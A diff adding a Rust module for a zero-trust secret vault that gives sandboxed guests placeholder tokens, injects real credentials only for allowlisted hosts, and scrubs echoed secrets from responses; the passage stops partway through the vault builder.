@@ -1,0 +1,1304 @@
+//! Zero-trust host-side secret vault, opaque placeholder tokens, in-flight request injection,
+//! and response scrubbing.
+//!
+//! Real credentials live strictly inside host memory wrapped in [`SecretValue`] (zeroized on drop
+//! and redacted in `Debug`). Guests only ever receive opaque [`PlaceholderToken`] values via
+//! [`SecretVault::guest_env`]. On outbound HTTP requests, the proxy substitutes placeholders
+//! strictly when the normalized destination host matches that secret's allowlist, blocks
+//! cross-host exfiltration attempts, and scrubs any echoed real secrets out of upstream responses
+//! before bytes ever return to the guest.
+
+use std::collections::{BTreeMap, BTreeSet};
+use std::fmt;
+
+use aho_corasick::{AhoCorasick, AhoCorasickBuilder, MatchKind};
+use base64::Engine as _;
+use base64::engine::general_purpose::{STANDARD as BASE64_STD, STANDARD_NO_PAD as BASE64_NO_PAD};
+use bytes::Bytes;
+use http::header::{AUTHORIZATION, CONTENT_LENGTH, HeaderName, HeaderValue};
+use http::{HeaderMap, Uri};
+use serde::{Deserialize, Serialize};
+use uuid::Uuid;
+use zeroize::Zeroize;
+
+use crate::error::{SecretError, SecretInjectionError};
+use crate::policy::{HostPattern, normalize_host};
+
+/// Minimum length in bytes for a caller-provided placeholder token to prevent accidental
+/// matching of short common words.
+pub const MIN_PLACEHOLDER_LEN: usize = 8;
+
+/// Prefix used for auto-generated high-entropy opaque placeholder tokens.
+pub const GENERATED_PLACEHOLDER_PREFIX: &str = "pumice_secret_";
+
+/// Host-side real credential material that is zeroized on drop and always redacted in `Debug`.
+#[derive(Clone, PartialEq, Eq)]
+pub struct SecretValue {
+    inner: String,
+}
+
+impl SecretValue {
+    /// Wrap a raw secret string after validating it is non-empty and contains no CR/LF/NUL bytes.
+    ///
+    /// # Errors
+    /// Returns [`SecretError::InvalidSecretValue`] if the value is empty or contains `\r`, `\n`,
+    /// or `\0`.
+    pub fn try_new(name: &str, value: impl Into<String>) -> Result<Self, SecretError> {
+        let inner = value.into();
+        if inner.is_empty() {
+            return Err(SecretError::InvalidSecretValue {
+                name: name.to_owned(),
+                reason: "secret value cannot be empty",
+            });
+        }
+        if inner.bytes().any(|b| matches!(b, b'\r' | b'\n' | b'\0')) {
+            return Err(SecretError::InvalidSecretValue {
+                name: name.to_owned(),
+                reason: "secret value cannot contain CR, LF, or NUL bytes",
+            });
+        }
+        Ok(Self { inner })
+    }
+
+    pub(crate) fn expose(&self) -> &str {
+        &self.inner
+    }
+
+    pub(crate) fn as_bytes(&self) -> &[u8] {
+        self.inner.as_bytes()
+    }
+}
+
+impl Drop for SecretValue {
+    fn drop(&mut self) {
+        self.inner.zeroize();
+    }
+}
+
+impl fmt::Debug for SecretValue {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.write_str("SecretValue([REDACTED])")
+    }
+}
+
+/// Opaque placeholder token safe to inject into guest environment variables and snapshots.
+///
+/// Generated tokens use the prefix `pumice_secret_` followed by 32 CSPRNG hex characters
+/// (unreserved ASCII characters that survive URL and header transport intact).
+#[derive(Debug, Clone, PartialEq, Eq, Hash, PartialOrd, Ord, Serialize, Deserialize)]
+#[serde(try_from = "String", into = "String")]
+pub struct PlaceholderToken(String);
+
+impl PlaceholderToken {
+    /// Generate a fresh high-entropy opaque placeholder token.
+    #[must_use]
+    pub fn generate() -> Self {
+        Self(format!(
+            "{GENERATED_PLACEHOLDER_PREFIX}{}",
+            Uuid::new_v4().simple()
+        ))
+    }
+
+    /// Validate a caller-supplied placeholder token.
+    ///
+    /// # Errors
+    /// Returns [`SecretError::InvalidPlaceholder`] if shorter than [`MIN_PLACEHOLDER_LEN`],
+    /// non-ASCII, or containing whitespace/control characters.
+    pub fn try_new(token: impl Into<String>) -> Result<Self, SecretError> {
+        let s = token.into();
+        if s.len() < MIN_PLACEHOLDER_LEN {
+            return Err(SecretError::InvalidPlaceholder {
+                reason: "placeholder token must be at least 8 bytes",
+            });
+        }
+        if !s.is_ascii()
+            || s.bytes()
+                .any(|b| b.is_ascii_whitespace() || b.is_ascii_control())
+        {
+            return Err(SecretError::InvalidPlaceholder {
+                reason: "placeholder token must contain only printable non-whitespace ASCII",
+            });
+        }
+        Ok(Self(s))
+    }
+
+    /// Borrow the token string.
+    #[must_use]
+    pub fn as_str(&self) -> &str {
+        &self.0
+    }
+}
+
+impl AsRef<str> for PlaceholderToken {
+    fn as_ref(&self) -> &str {
+        &self.0
+    }
+}
+
+impl fmt::Display for PlaceholderToken {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.write_str(&self.0)
+    }
+}
+
+impl TryFrom<String> for PlaceholderToken {
+    type Error = SecretError;
+
+    fn try_from(value: String) -> Result<Self, Self::Error> {
+        Self::try_new(value)
+    }
+}
+
+impl From<PlaceholderToken> for String {
+    fn from(value: PlaceholderToken) -> Self {
+        value.0
+    }
+}
+
+/// Request components where a secret's placeholder may be substituted on allowlisted hosts.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize)]
+pub struct InjectionTargets {
+    headers: bool,
+    query: bool,
+    body: bool,
+}
+
+impl Default for InjectionTargets {
+    fn default() -> Self {
+        Self::headers_only()
+    }
+}
+
+impl InjectionTargets {
+    /// Permit substitution only in HTTP headers (including decoded `Authorization: Basic`
+    /// credentials). Recommended default to keep secrets out of URLs and bodies.
+    #[must_use]
+    pub const fn headers_only() -> Self {
+        Self {
+            headers: true,
+            query: false,
+            body: false,
+        }
+    }
+
+    /// Permit substitution in HTTP headers and request bodies.
+    #[must_use]
+    pub const fn headers_and_body() -> Self {
+        Self {
+            headers: true,
+            query: false,
+            body: true,
+        }
+    }
+
+    /// Permit substitution in HTTP headers, URL path/query, and request bodies.
+    #[must_use]
+    pub const fn all() -> Self {
+        Self {
+            headers: true,
+            query: true,
+            body: true,
+        }
+    }
+
+    /// Enable header substitution (including `Authorization: Basic`).
+    #[must_use]
+    pub const fn with_headers(mut self) -> Self {
+        self.headers = true;
+        self
+    }
+
+    /// Enable URL path/query substitution.
+    #[must_use]
+    pub const fn with_query(mut self) -> Self {
+        self.query = true;
+        self
+    }
+
+    /// Enable request body substitution.
+    #[must_use]
+    pub const fn with_body(mut self) -> Self {
+        self.body = true;
+        self
+    }
+
+    /// Return whether header substitution is enabled.
+    #[must_use]
+    pub const fn allows_headers(&self) -> bool {
+        self.headers
+    }
+
+    /// Return whether query substitution is enabled.
+    #[must_use]
+    pub const fn allows_query(&self) -> bool {
+        self.query
+    }
+
+    /// Return whether body substitution is enabled.
+    #[must_use]
+    pub const fn allows_body(&self) -> bool {
+        self.body
+    }
+
+    const fn allows_location(&self, location: RequestLocation) -> bool {
+        match location {
+            RequestLocation::Headers => self.headers,
+            RequestLocation::Query => self.query,
+            RequestLocation::Body => self.body,
+        }
+    }
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum RequestLocation {
+    Headers,
+    Query,
+    Body,
+}
+
+impl RequestLocation {
+    const fn as_str(self) -> &'static str {
+        match self {
+            Self::Headers => "headers",
+            Self::Query => "query",
+            Self::Body => "body",
+        }
+    }
+}
+
+/// Action taken when a registered placeholder appears on a request whose destination host or
+/// request component is not authorized for that secret.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Default, Serialize, Deserialize)]
+#[serde(rename_all = "snake_case")]
+pub enum PlaceholderMismatchAction {
+    /// Reject the outbound request with `403 Forbidden` (recommended zero-trust default).
+    #[default]
+    RejectRequest,
+    /// Leave the opaque placeholder untouched and forward the request without substituting the
+    /// real secret.
+    LeaveOpaque,
+}
+
+/// Binding between a logical secret name, an opaque guest placeholder, the host-side real
+/// credential, and the exact host allowlist where injection is permitted.
+#[derive(Clone)]
+pub struct SecretBinding {
+    name: String,
+    placeholder: PlaceholderToken,
+    secret: SecretValue,
+    allowed_hosts: Vec<HostPattern>,
+    targets: InjectionTargets,
+}
+
+impl SecretBinding {
+    /// Construct a validated [`SecretBinding`].
+    ///
+    /// # Errors
+    /// Returns [`SecretError`] if `name` is invalid, `secret` is invalid, or `allowed_hosts` is
+    /// empty.
+    pub fn try_new(
+        name: impl Into<String>,
+        placeholder: PlaceholderToken,
+        secret: SecretValue,
+        allowed_hosts: Vec<HostPattern>,
+        targets: InjectionTargets,
+    ) -> Result<Self, SecretError> {
+        let name = name.into();
+        if name.is_empty()
+            || !name
+                .bytes()
+                .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'-' | b'.'))
+        {
+            return Err(SecretError::InvalidName {
+                name,
+                reason: "secret name must be non-empty ASCII alphanumeric, `_`, `-`, or `.`",
+            });
+        }
+        if allowed_hosts.is_empty() {
+            return Err(SecretError::EmptyAllowedHosts { name });
+        }
+        Ok(Self {
+            name,
+            placeholder,
+            secret,
+            allowed_hosts,
+            targets,
+        })
+    }
+
+    /// Logical name of this secret (for example `OPENAI_API_KEY`).
+    #[must_use]
+    pub fn name(&self) -> &str {
+        &self.name
+    }
+
+    /// Opaque guest-visible placeholder token.
+    #[must_use]
+    pub fn placeholder(&self) -> &PlaceholderToken {
+        &self.placeholder
+    }
+
+    /// Allowed destination host patterns for this secret.
+    #[must_use]
+    pub fn allowed_hosts(&self) -> &[HostPattern] {
+        &self.allowed_hosts
+    }
+
+    /// Request components where this secret may be substituted.
+    #[must_use]
+    pub const fn targets(&self) -> InjectionTargets {
+        self.targets
+    }
+
+    /// Return `true` if this secret is authorized for injection on `target_host`.
+    #[must_use]
+    pub fn allows_host(&self, target_host: &str) -> bool {
+        self.allowed_hosts
+            .iter()
+            .any(|pattern| pattern.matches_host(target_host))
+    }
+}
+
+impl fmt::Debug for SecretBinding {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.debug_struct("SecretBinding")
+            .field("name", &self.name)
+            .field("placeholder", &self.placeholder)
+            .field("secret", &"[REDACTED]")
+            .field("allowed_hosts", &self.allowed_hosts)
+            .field("targets", &self.targets)
+            .finish()
+    }
+}
+
+#[derive(Clone, PartialEq, Eq)]
+struct EncodedScrubPair {
+    secret_name: String,
+    encoded_real: SecretValue,
+    encoded_placeholder: String,
+}
+
+impl fmt::Debug for EncodedScrubPair {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.debug_struct("EncodedScrubPair")
+            .field("secret_name", &self.secret_name)
+            .field("encoded_real", &"[REDACTED]")
+            .finish()
+    }
+}
+
+/// Summary of secrets injected into an outbound HTTP request (names only — never values).
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct InjectionReport {
+    /// Deduplicated names of secrets substituted into the outbound request.
+    pub injected_secret_names: Vec<String>,
+    /// Any derived encodings (such as rewritten `Basic` base64 payloads) sent upstream on this
+    /// request so response scrubbing can also redact echoed encoded credentials.
+    encoded_pairs: Vec<EncodedScrubPair>,
+}
+
+/// Summary of real secret values scrubbed out of an inbound HTTP response.
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct ScrubReport {
+    /// Deduplicated names of secrets scrubbed from the response.
+    pub scrubbed_secret_names: Vec<String>,
+    /// Total number of secret occurrences replaced with opaque placeholders.
+    pub occurrences: usize,
+}
+
+#[derive(Clone)]
+struct ScrubEntry {
+    secret_name: String,
+    placeholder: String,
+}
+
+/// Compiled host-side secret vault performing O(n) placeholder injection and response scrubbing.
+#[derive(Clone)]
+pub struct SecretVault {
+    bindings: Vec<SecretBinding>,
+    placeholder_matcher: Option<AhoCorasick>,
+    secret_matcher: Option<AhoCorasick>,
+    scrub_entries: Vec<ScrubEntry>,
+    mismatch_action: PlaceholderMismatchAction,
+}
+
+impl Default for SecretVault {
+    fn default() -> Self {
+        Self::empty()
+    }
+}
+
+impl fmt::Debug for SecretVault {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.debug_struct("SecretVault")
+            .field("binding_count", &self.bindings.len())
+            .field(
+                "secret_names",
+                &self
+                    .bindings
+                    .iter()
+                    .map(SecretBinding::name)
+                    .collect::<Vec<_>>(),
+            )
+            .field("mismatch_action", &self.mismatch_action)
+            .finish()
+    }
+}
+
+impl SecretVault {
+    /// Create an empty vault with no registered secrets.
+    #[must_use]
+    pub fn empty() -> Self {
+        Self {
+            bindings: Vec::new(),
+            placeholder_matcher: None,
+            secret_matcher: None,
+            scrub_entries: Vec::new(),
+            mismatch_action: PlaceholderMismatchAction::RejectRequest,
+        }
+    }
+
+    /// Start building a [`SecretVault`].
+    #[must_use]
+    pub fn builder() -> SecretVaultBuilder {
+        SecretVaultBuilder::default()
+    }
+
+    /// Return the number of registered secret bindings.
+    #[must_use]
+    pub fn len(&self) -> usize {
+        self.bindings.len()
+    }
+
+    /// Return `true` if no secrets are registered.
+    #[must_use]
+    pub fn is_empty(&self) -> bool {
+        self.bindings.is_empty()
+    }
+
+    /// Return the configured [`PlaceholderMismatchAction`].
+    #[must_use]
+    pub const fn mismatch_action(&self) -> PlaceholderMismatchAction {
+        self.mismatch_action
+    }
+
+    /// Return a map of `{ secret_name -> opaque_placeholder }` suitable for exporting into guest
+    /// environment variables. Real credential values are NEVER included.
+    #[must_use]
+    pub fn guest_env(&self) -> BTreeMap<String, String> {
+        self.bindings
+            .iter()
+            .map(|b| (b.name.clone(), b.placeholder.as_str().to_owned()))
+            .collect()
+    }
+
+    /// Inspect an outbound HTTP request targeting `target_host`, enforce per-secret host/location
+    /// authorization, and substitute authorized placeholders with real secrets in-flight.
+    ///
+    /// Performs two-phase validation before mutation so a rejected request is never partially
+    /// rewritten.
+    ///
+    /// # Errors
+    /// Returns [`SecretInjectionError::HostMismatch`] or
+    /// [`SecretInjectionError::TargetDisallowed`] when [`PlaceholderMismatchAction::RejectRequest`]
+    /// is active and a placeholder violates scope, or [`SecretInjectionError::InvalidRewrittenHttp`]
+    /// if substituting a secret produces invalid HTTP framing.
+    pub fn inject_request(
+        &self,
+        target_host: &str,
+        headers: &mut HeaderMap,
+        uri: &mut Uri,
+        body: &mut Bytes,
+    ) -> Result<InjectionReport, SecretInjectionError> {
+        let Some(matcher) = &self.placeholder_matcher else {
+            return Ok(InjectionReport::default());
+        };
+
+        let normalized_host =
+            normalize_host(target_host).unwrap_or_else(|_| target_host.to_ascii_lowercase());
+
+        // Phase 1: scan headers (including decoded Basic auth), URI path+query, and body.
+        self.validate_headers(matcher, &normalized_host, headers)?;
+        if let Some(pq) = uri.path_and_query() {
+            self.validate_bytes(
+                matcher,
+                &normalized_host,
+                RequestLocation::Query,
+                pq.as_str().as_bytes(),
+            )?;
+        }
+        self.validate_bytes(
+            matcher,
+            &normalized_host,
+            RequestLocation::Body,
+            body.as_ref(),
+        )?;
+
+        // Phase 2: perform authorized substitutions.
+        let mut injected = BTreeSet::new();
+        let mut encoded_pairs = Vec::new();
+
+        self.rewrite_headers(
+            matcher,
+            &normalized_host,
+            headers,
+            &mut injected,
+            &mut encoded_pairs,
+        )?;
+        self.rewrite_uri(matcher, &normalized_host, uri, &mut injected)?;
+        let body_changed = self.rewrite_body(matcher, &normalized_host, body, &mut injected);
+
+        if body_changed {
+            update_content_length(headers, body.len());
+        }
+
+        Ok(InjectionReport {
+            injected_secret_names: injected.into_iter().collect(),
+            encoded_pairs,
+        })
+    }
+
+    /// Scrub any registered real secret values from upstream HTTP response headers and body,
+    /// replacing them with their opaque placeholders so real credentials cannot be echoed back
+    /// into guest RAM.
+    pub fn scrub_response(&self, headers: &mut HeaderMap, body: &mut Bytes) -> ScrubReport {
+        self.scrub_response_with_report(&InjectionReport::default(), headers, body)
+    }
+
+    /// Scrub both raw registered real secrets AND any request-derived credential encodings (such
+    /// as rewritten `Authorization: Basic <base64>` payloads from `report`) out of upstream
+    /// response headers and body.
+    pub fn scrub_response_with_report(
+        &self,
+        report: &InjectionReport,
+        headers: &mut HeaderMap,
+        body: &mut Bytes,
+    ) -> ScrubReport {
+        let Some(matcher) = &self.secret_matcher else {
+            return ScrubReport::default();
+        };
+
+        let mut scrubbed_names = BTreeSet::new();
+        let mut occurrences = 0usize;
+
+        let encoded_matcher = build_encoded_scrub_matcher(&report.encoded_pairs);
+
+        let mut rebuilt_headers: Vec<(HeaderName, HeaderValue)> = Vec::with_capacity(headers.len());
+        let mut any_header_changed = false;
+
+        for (name, value) in headers.iter() {
+            let mut current = value.as_bytes().to_vec();
+            let mut changed = false;
+
+            if let Some(ref enc_matcher) = encoded_matcher
+                && let Some((new_bytes, count)) = scrub_encoded_bytes(
+                    enc_matcher,
+                    &report.encoded_pairs,
+                    &current,
+                    &mut scrubbed_names,
+                )
+            {
+                occurrences += count;
+                current = new_bytes;
+                changed = true;
+            }
+
+            if let Some((new_bytes, count)) =
+                self.scrub_bytes(matcher, &current, &mut scrubbed_names)
+            {
+                occurrences += count;
+                current = new_bytes;
+                changed = true;
+            } else if let Some((prefix, decoded)) = decode_basic_auth_header(name, &current)
+                && let Some((new_decoded, count)) =
+                    self.scrub_bytes(matcher, &decoded, &mut scrubbed_names)
+            {
+                occurrences += count;
+                current = format!("{prefix}{}", BASE64_STD.encode(new_decoded)).into_bytes();
+                changed = true;
+            }
+
+            if changed && let Ok(hv) = HeaderValue::from_bytes(&current) {
+                rebuilt_headers.push((name.clone(), hv));
+                any_header_changed = true;
+            } else {
+                rebuilt_headers.push((name.clone(), value.clone()));
+            }
+        }
+
+        if any_header_changed {
+            headers.clear();
+            for (name, value) in rebuilt_headers {
+                headers.append(name, value);
+            }
+        }
+
+        let mut current_body = body.as_ref().to_vec();
+        let mut body_changed = false;
+
+        if let Some(ref enc_matcher) = encoded_matcher
+            && let Some((new_body, count)) = scrub_encoded_bytes(
+                enc_matcher,
+                &report.encoded_pairs,
+                &current_body,
+                &mut scrubbed_names,
+            )
+        {
+            occurrences += count;
+            current_body = new_body;
+            body_changed = true;
+        }
+
+        if let Some((new_body, count)) =
+            self.scrub_bytes(matcher, &current_body, &mut scrubbed_names)
+        {
+            occurrences += count;
+            current_body = new_body;
+            body_changed = true;
+        }
+
+        if body_changed {
+            *body = Bytes::from(current_body);
+            if headers.contains_key(CONTENT_LENGTH) {
+                update_content_length(headers, body.len());
+            }
+        }
+
+        ScrubReport {
+            scrubbed_secret_names: scrubbed_names.into_iter().collect(),
+            occurrences,
+        }
+    }
+
+    fn validate_headers(
+        &self,
+        matcher: &AhoCorasick,
+        target_host: &str,
+        headers: &HeaderMap,
+    ) -> Result<(), SecretInjectionError> {
+        for (name, value) in headers {
+            let raw = value.as_bytes();
+            self.validate_bytes(matcher, target_host, RequestLocation::Headers, raw)?;
+            if let Some((_, decoded)) = decode_basic_auth_header(name, raw) {
+                self.validate_bytes(matcher, target_host, RequestLocation::Headers, &decoded)?;
+            }
+        }
+        Ok(())
+    }
+
+    fn validate_bytes(
+        &self,
+        matcher: &AhoCorasick,
+        target_host: &str,
+        location: RequestLocation,
+        haystack: &[u8],
+    ) -> Result<(), SecretInjectionError> {
+        for m in matcher.find_iter(haystack) {
+            let binding = &self.bindings[m.pattern().as_usize()];
+            if !binding.allows_host(target_host) {
+                if self.mismatch_action == PlaceholderMismatchAction::RejectRequest {
+                    return Err(SecretInjectionError::HostMismatch {
+                        secret_name: binding.name.clone(),
+                        target_host: target_host.to_owned(),
+                    });
+                }
+                continue;
+            }
+            if !binding.targets.allows_location(location)
+                && self.mismatch_action == PlaceholderMismatchAction::RejectRequest
+            {
+                return Err(SecretInjectionError::TargetDisallowed {
+                    secret_name: binding.name.clone(),
+                    location: location.as_str(),
+                });
+            }
+        }
+        Ok(())
+    }
+
+    fn rewrite_headers(
+        &self,
+        matcher: &AhoCorasick,
+        target_host: &str,
+        headers: &mut HeaderMap,
+        injected: &mut BTreeSet<String>,
+        encoded_pairs: &mut Vec<EncodedScrubPair>,
+    ) -> Result<(), SecretInjectionError> {
+        let mut rebuilt: Vec<(HeaderName, HeaderValue)> = Vec::with_capacity(headers.len());
+        let mut any_changed = false;
+
+        for (name, value) in headers.iter() {
+            let raw = value.as_bytes();
+            if let Some((prefix, decoded)) = decode_basic_auth_header(name, raw)
+                && let Some((rewritten, names)) = self.replace_authorized(
+                    matcher,
+                    target_host,
+                    RequestLocation::Headers,
+                    &decoded,
+                )
+            {
+                let original_b64 = BASE64_STD.encode(&decoded);
+                let real_b64 = BASE64_STD.encode(&rewritten);
+                let encoded = format!("{prefix}{real_b64}");
+                let hv = HeaderValue::from_str(&encoded).map_err(|_| {
+                    SecretInjectionError::InvalidRewrittenHttp {
+                        secret_name: names.first().cloned().unwrap_or_default(),
+                        location: "header",
+                    }
+                })?;
+                if let Some(first_name) = names.first() {
+                    if let Ok(encoded_real) = SecretValue::try_new(first_name, real_b64.clone()) {
+                        encoded_pairs.push(EncodedScrubPair {
+                            secret_name: first_name.clone(),
+                            encoded_real,
+                            encoded_placeholder: original_b64.clone(),
+                        });
+                    }
+                    let unpadded_real = real_b64.trim_end_matches('=');
+                    if unpadded_real.len() < real_b64.len()
+                        && let Ok(encoded_real) =
+                            SecretValue::try_new(first_name, unpadded_real.to_owned())
+                    {
+                        encoded_pairs.push(EncodedScrubPair {
+                            secret_name: first_name.clone(),
+                            encoded_real,
+                            encoded_placeholder: original_b64.trim_end_matches('=').to_owned(),
+                        });
+                    }
+                }
+                injected.extend(names);
+                rebuilt.push((name.clone(), hv));
+                any_changed = true;
+                continue;
+            }
+
+            if let Some((rewritten, names)) =
+                self.replace_authorized(matcher, target_host, RequestLocation::Headers, raw)
+            {
+                let hv = HeaderValue::from_bytes(&rewritten).map_err(|_| {
+                    SecretInjectionError::InvalidRewrittenHttp {
+                        secret_name: names.first().cloned().unwrap_or_default(),
+                        location: "header",
+                    }
+                })?;
+                injected.extend(names);
+                rebuilt.push((name.clone(), hv));
+                any_changed = true;
+            } else {
+                rebuilt.push((name.clone(), value.clone()));
+            }
+        }
+
+        if any_changed {
+            headers.clear();
+            for (name, value) in rebuilt {
+                headers.append(name, value);
+            }
+        }
+        Ok(())
+    }
+
+    fn rewrite_uri(
+        &self,
+        matcher: &AhoCorasick,
+        target_host: &str,
+        uri: &mut Uri,
+        injected: &mut BTreeSet<String>,
+    ) -> Result<(), SecretInjectionError> {
+        let Some(pq) = uri.path_and_query() else {
+            return Ok(());
+        };
+        let Some((rewritten, names)) = self.replace_authorized(
+            matcher,
+            target_host,
+            RequestLocation::Query,
+            pq.as_str().as_bytes(),
+        ) else {
+            return Ok(());
+        };
+
+        let mut parts = uri.clone().into_parts();
+        let new_pq = http::uri::PathAndQuery::try_from(rewritten).map_err(|_| {
+            SecretInjectionError::InvalidRewrittenHttp {
+                secret_name: names.first().cloned().unwrap_or_default(),
+                location: "uri",
+            }
+        })?;
+        parts.path_and_query = Some(new_pq);
+        *uri = Uri::from_parts(parts).map_err(|_| SecretInjectionError::InvalidRewrittenHttp {
+            secret_name: names.first().cloned().unwrap_or_default(),
+            location: "uri",
+        })?;
+        injected.extend(names);
+        Ok(())
+    }
+
+    fn rewrite_body(
+        &self,
+        matcher: &AhoCorasick,
+        target_host: &str,
+        body: &mut Bytes,
+        injected: &mut BTreeSet<String>,
+    ) -> bool {
+        let Some((rewritten, names)) =
+            self.replace_authorized(matcher, target_host, RequestLocation::Body, body.as_ref())
+        else {
+            return false;
+        };
+        *body = Bytes::from(rewritten);
+        injected.extend(names);
+        true
+    }
+
+    fn replace_authorized(
+        &self,
+        matcher: &AhoCorasick,
+        target_host: &str,
+        location: RequestLocation,
+        input: &[u8],
+    ) -> Option<(Vec<u8>, Vec<String>)> {
+        let mut out: Option<Vec<u8>> = None;
+        let mut last_end = 0usize;
+        let mut used_names = Vec::new();
+
+        for m in matcher.find_iter(input) {
+            let binding = &self.bindings[m.pattern().as_usize()];
+            if !binding.allows_host(target_host) || !binding.targets.allows_location(location) {
+                continue;
+            }
+            let buf = out.get_or_insert_with(|| Vec::with_capacity(input.len() + 32));
+            buf.extend_from_slice(&input[last_end..m.start()]);
+            buf.extend_from_slice(binding.secret.as_bytes());
+            last_end = m.end();
+            used_names.push(binding.name.clone());
+        }
+
+        out.map(|mut buf| {
+            buf.extend_from_slice(&input[last_end..]);
+            (buf, used_names)
+        })
+    }
+
+    fn scrub_bytes(
+        &self,
+        matcher: &AhoCorasick,
+        input: &[u8],
+        scrubbed_names: &mut BTreeSet<String>,
+    ) -> Option<(Vec<u8>, usize)> {
+        let mut out: Option<Vec<u8>> = None;
+        let mut last_end = 0usize;
+        let mut count = 0usize;
+
+        for m in matcher.find_iter(input) {
+            let entry = &self.scrub_entries[m.pattern().as_usize()];
+            let buf = out.get_or_insert_with(|| Vec::with_capacity(input.len()));
+            buf.extend_from_slice(&input[last_end..m.start()]);
+            buf.extend_from_slice(entry.placeholder.as_bytes());
+            last_end = m.end();
+            count += 1;
+            scrubbed_names.insert(entry.secret_name.clone());
+        }
+
+        out.map(|mut buf| {
+            buf.extend_from_slice(&input[last_end..]);
+            (buf, count)
+        })
+    }
+}
+
+fn build_encoded_scrub_matcher(pairs: &[EncodedScrubPair]) -> Option<AhoCorasick> {
+    if pairs.is_empty() {
+        return None;
+    }
+    let patterns: Vec<&[u8]> = pairs.iter().map(|p| p.encoded_real.as_bytes()).collect();
+    AhoCorasickBuilder::new()
+        .match_kind(MatchKind::LeftmostLongest)
+        .build(&patterns)
+        .ok()
+}
+
+fn scrub_encoded_bytes(
+    matcher: &AhoCorasick,
+    pairs: &[EncodedScrubPair],
+    input: &[u8],
+    scrubbed_names: &mut BTreeSet<String>,
+) -> Option<(Vec<u8>, usize)> {
+    let mut out: Option<Vec<u8>> = None;
+    let mut last_end = 0usize;
+    let mut count = 0usize;
+
+    for m in matcher.find_iter(input) {
+        let pair = &pairs[m.pattern().as_usize()];
+        let buf = out.get_or_insert_with(|| Vec::with_capacity(input.len()));
+        buf.extend_from_slice(&input[last_end..m.start()]);
+        buf.extend_from_slice(pair.encoded_placeholder.as_bytes());
+        last_end = m.end();
+        count += 1;
+        scrubbed_names.insert(pair.secret_name.clone());
+    }
+
+    out.map(|mut buf| {
+        buf.extend_from_slice(&input[last_end..]);
+        (buf, count)
+    })
+}
+
+fn decode_basic_auth_header(name: &HeaderName, raw: &[u8]) -> Option<(&'static str, Vec<u8>)> {
+    if name != AUTHORIZATION {
+        return None;
+    }
+    let s = std::str::from_utf8(raw).ok()?;
+    let rest = if let Some(r) = s.strip_prefix("Basic ") {
+        r
+    } else if s.len() >= 6 && s[..6].eq_ignore_ascii_case("basic ") {
+        &s[6..]
+    } else {
+        return None;
+    };
+    let trimmed = rest.trim();
+    let decoded = BASE64_STD
+        .decode(trimmed)
+        .or_else(|_| BASE64_NO_PAD.decode(trimmed))
+        .ok()?;
+    Some(("Basic ", decoded))
+}
+
+fn update_content_length(headers: &mut HeaderMap, len: usize) {
+    if let Ok(val) = HeaderValue::from_str(&len.to_string()) {
+        headers.insert(CONTENT_LENGTH, val);
+    }
+}
+
+/// Builder for [`SecretVault`].
+#[derive(Debug, Default)]
+pub struct SecretVaultBuilder {
+    bindings: Vec<SecretBinding>,
+    mismatch_action: PlaceholderMismatchAction,
+}
+
+impl SecretVaultBuilder {
+    /// Add a [`SecretBinding`] to the vault.
+    pub fn add_binding(&mut self, binding: SecretBinding) -> &mut Self {
+        self.bindings.push(binding);
+        self
+    }
+
+    /// Configure how mismatched placeholder scopes are handled.
+    pub fn mismatch_action(&mut self, action: PlaceholderMismatchAction) -> &mut Self {
+        self.mismatch_action = action;
+        self
+    }
+
+    /// Validate all bindings and compile the Aho-Corasick substitution & scrubbing automatons.
+    ///
+    /// # Errors
+    /// Returns [`SecretError`] on duplicate secret names, duplicate or overlapping placeholder
+    /// tokens, or automaton compilation failure.
+    pub fn build(self) -> Result<SecretVault, SecretError> {
+        let mut seen_names = BTreeSet::new();
+        for binding in &self.bindings {
+            if !seen_names.insert(binding.name.as_str()) {
+                return Err(SecretError::DuplicateName {
+                    name: binding.name.clone(),
+                });
+            }
+        }
+
+        // Prevent duplicate or substring-overlapping placeholders.
+        for (i, a) in self.bindings.iter().enumerate() {
+            for b in self.bindings.iter().skip(i + 1) {
+                let pa = a.placeholder.as_str();
+                let pb = b.placeholder.as_str();
+                if pa == pb {
+                    return Err(SecretError::ConflictingPlaceholder {
+                        name: b.name.clone(),
+                        reason: "duplicate placeholder token",
+                    });
+                }
+                if pa.contains(pb) || pb.contains(pa) {
+                    return Err(SecretError::ConflictingPlaceholder {
+                        name: b.name.clone(),
+                        reason: "placeholder token overlaps as a substring of another placeholder",
+                    });
+                }
+            }
+        }
+
+        if self.bindings.is_empty() {
+            return Ok(SecretVault {
+                bindings: Vec::new(),
+                placeholder_matcher: None,
+                secret_matcher: None,
+                scrub_entries: Vec::new(),
+                mismatch_action: self.mismatch_action,
+            });
+        }
+
+        let placeholder_patterns: Vec<&[u8]> = self
+            .bindings
+            .iter()
+            .map(|b| b.placeholder.as_str().as_bytes())
+            .collect();
+        let placeholder_matcher = AhoCorasickBuilder::new()
+            .match_kind(MatchKind::LeftmostLongest)
+            .build(&placeholder_patterns)
+            .map_err(|e| SecretError::MatcherBuild(e.to_string()))?;
+
+        // Deduplicate secret values for response scrubbing.
+        let mut seen_secrets = BTreeSet::new();
+        let mut secret_patterns: Vec<&[u8]> = Vec::new();
+        let mut scrub_entries: Vec<ScrubEntry> = Vec::new();
+        for binding in &self.bindings {
+            if seen_secrets.insert(binding.secret.expose()) {
+                secret_patterns.push(binding.secret.as_bytes());
+                scrub_entries.push(ScrubEntry {
+                    secret_name: binding.name.clone(),
+                    placeholder: binding.placeholder.as_str().to_owned(),
+                });
+            }
+        }
+
+        let secret_matcher = AhoCorasickBuilder::new()
+            .match_kind(MatchKind::LeftmostLongest)
+            .build(&secret_patterns)
+            .map_err(|e| SecretError::MatcherBuild(e.to_string()))?;
+
+        Ok(SecretVault {
+            bindings: self.bindings,
